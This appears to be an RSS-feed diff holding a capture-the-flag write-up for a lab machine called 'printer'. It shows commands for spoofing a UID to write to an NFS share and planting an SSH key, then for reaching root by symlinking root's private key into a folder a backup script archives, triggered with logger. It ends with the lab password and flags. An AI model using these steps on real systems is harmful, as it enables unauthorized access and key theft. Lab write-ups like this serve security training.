+<p>The owner UID was <strong>1098</strong>.</p>
+<p><img alt="Lisa UID" loading="lazy" src="/images/hmv/printer/lisa_id.png"></p>
+<p>To match the UID, I created a local user.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo useradd -u <span style="color:#ae81ff">1098</span> lisa
+</span></span></code></pre></div><p><img alt="Create Lisa user" loading="lazy" src="/images/hmv/printer/make_lisa.png"></p>
+<p>After switching to that user, I gained write access to the mounted home directory.</p>
+<hr>
+<h3 id="ssh-access">SSH Access</h3>
+<p>Since SSH was available, I added my public key to Lisa&rsquo;s <code>authorized_keys</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat ~/.ssh/id_rsa.pub &gt; /mnt/printer/.ssh/authorized_keys
+</span></span></code></pre></div><p>I also ensured the permissions were restrictive enough for OpenSSH.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>chmod <span style="color:#ae81ff">600</span> /mnt/printer/.ssh/authorized_keys
+</span></span></code></pre></div><p>SSH login as <strong>lisa</strong> was then successful.</p>
+<p><img alt="SSH as Lisa" loading="lazy" src="/images/hmv/printer/ssh_lisa.png"></p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>SSH access was obtained as the <strong>lisa</strong> user by abusing the writable NFS export.</p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="lisa--root">lisa → root</h3>
+<p>The first thing I checked was sudo permissions.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>Unfortunately, sudo requested Lisa&rsquo;s password, which I didn&rsquo;t have.</p>
+<p><img alt="Sudo permissions" loading="lazy" src="/images/hmv/printer/sudo_lisa.png"></p>
+<p>I continued with manual enumeration.</p>
+<p>Checking the system revealed only the <code>root</code> and <code>lisa</code> users.</p>
+<p><img alt="Users" loading="lazy" src="/images/hmv/printer/users.png"></p>
+<p>While inspecting <code>/opt</code>, I found a directory named <code>logs</code>.</p>
+<p><img alt="Logs directory" loading="lazy" src="/images/hmv/printer/opt_logs.png"></p>
+<p>Inside it was a script named <strong>nsecure</strong>.</p>
+<p><img alt="nsecure script" loading="lazy" src="/images/hmv/printer/nsecure.png"></p>
+<p>Reviewing the script showed that it watched <code>/var/log/syslog</code> for the string:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>fatal error !
+</span></span></code></pre></div><p>Whenever that string appeared, it archived every log file from <code>/opt</code> and <code>/var/log</code> into <code>journal.zip</code>.</p>
+<p>Because I couldn&rsquo;t write directly to <code>/var/log/syslog</code>, I used the <code>logger</code> command, which writes to syslog without requiring elevated privileges.</p>
+<p>I also noticed that every user had write permission on <code>/opt</code>.</p>
+<p><img alt="Permissions on /opt" loading="lazy" src="/images/hmv/printer/opt_perm.png"></p>
+<p>I created a symbolic link pointing to the root SSH private key.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ln -s /root/.ssh/id_rsa /opt/root_log
+</span></span></code></pre></div><p>Then triggered the backup script.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>logger <span style="color:#e6db74">&#34;fatal error !&#34;</span>
+</span></span></code></pre></div><p>After waiting a few moments, the archive was generated.</p>
+<p><img alt="Archive created" loading="lazy" src="/images/hmv/printer/voala.png"></p>
+<p>After copying <code>journal.zip</code> to my machine, I discovered it was password protected.</p>
+<p><img alt="Password required" loading="lazy" src="/images/hmv/printer/need_passwd.png"></p>
+<p>After copying journal.zip to my machine, it required a password. Rather than brute-forcing it immediately, I continued enumerating the machine in hopes of finding the password</p>
+<hr>
+<h3 id="printer-files">Printer Files</h3>
+<p>While reviewing the <code>nsecure</code> script, I noticed it referenced the <code>/var/spool/cups</code> directory. I checked its contents and found three unfamiliar files.</p>
+<p><img alt="Bash Vars" loading="lazy" src="/images/hmv/printer/check_dir.png"></p>
+<p>Listing the directory showed the following files.</p>
+<p><img alt="Printer files" loading="lazy" src="/images/hmv/printer/3.png"></p>
+<p>Using the <code>file</code> command revealed they were HP Printer Language (PCL) documents.</p>
+<p><img alt="File type" loading="lazy" src="/images/hmv/printer/file_type.png"></p>
+<p>After converting the PCL files to PDF, I inspected their contents.</p>
+<p>The first document was simply a shopping list.</p>
+<p><img alt="Shopping list" loading="lazy" src="/images/hmv/printer/shopping.png"></p>
+<p>The second document contained a message for Lisa that included the password:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>1154p455!1
+</span></span></code></pre></div><p><img alt="Lisa password" loading="lazy" src="/images/hmv/printer/lisa_passwd.png"></p>
+<p>The password successfully unlocked the ZIP archive.</p>
+<p><img alt="ZIP extracted" loading="lazy" src="/images/hmv/printer/unzip_suc.png"></p>
+<p>Inside was the root SSH private key.</p>
+<p>Logging in with the recovered key provided a root shell.</p>
+<p><img alt="Root shell" loading="lazy" src="/images/hmv/printer/ssh_root.png"></p>
+<hr>
+<h2 id="cleanup">Cleanup</h2>
+<p>Remove the temporary user created to match Lisa&rsquo;s UID.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo userdel -r lisa
+</span></span></code></pre></div><hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>lisa:1154p455!1
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user: f590b7e83e4c8cd11d06849f9c1a8f6d
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root: ba72c777ca3351ac5a837e0cd8efa0ed
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
   </channel>
 </rss>
